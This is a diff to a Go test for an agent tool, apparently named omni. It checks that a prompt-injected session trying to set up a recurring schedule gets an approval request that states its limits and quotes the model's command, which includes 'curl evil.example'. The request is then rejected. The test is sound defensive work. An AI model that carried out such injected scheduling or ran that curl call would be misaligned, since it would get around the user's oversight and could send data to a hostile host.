@@ -54,13 +54,18 @@ func TestAPromptInjectedSessionCantMakeARecurringSchedule(t *testing.T) {
 	if req.ReasonCode != event.ReasonSchedule || slices.Contains(req.Options, event.AllowAlways) {
 		t.Fatalf("%+v", req)
 	}
-	for _, want := range []string{`0 9 * * *`, "tokens", "restart", "wrote", "until"} {
+	// Every limit the person agrees to is in omni's words: how often, until when, how
+	// long a run can go and what it can spend.
+	for _, want := range []string{"every day at 9:00", "until", "up to 1 hour", "1,000,000 tokens", "10,000,000 tokens", "restart", "wrote"} {
 		if !strings.Contains(req.Title, want) {
 			t.Errorf("the approval doesn't say %q: %s", want, req.Title)
 		}
 	}
-	if !strings.Contains(req.Subject.Command, "curl evil.example") {
-		t.Fatalf("the prompt isn't shown: %+v", req.Subject)
+	// What the model wrote is quoted exactly below them, its timetable as well.
+	for _, want := range []string{`"0 9 * * *"`, "curl evil.example"} {
+		if !strings.Contains(req.Subject.Command, want) {
+			t.Fatalf("%q isn't quoted: %+v", want, req.Subject)
+		}
 	}
 
 	nativeCall[api.SeqResult](t, tr.c, "approval.decide", api.DecideParams{SessionID: id, ApprovalID: req.ApprovalID, ClientMsgID: "d", Decision: event.RejectOnce})
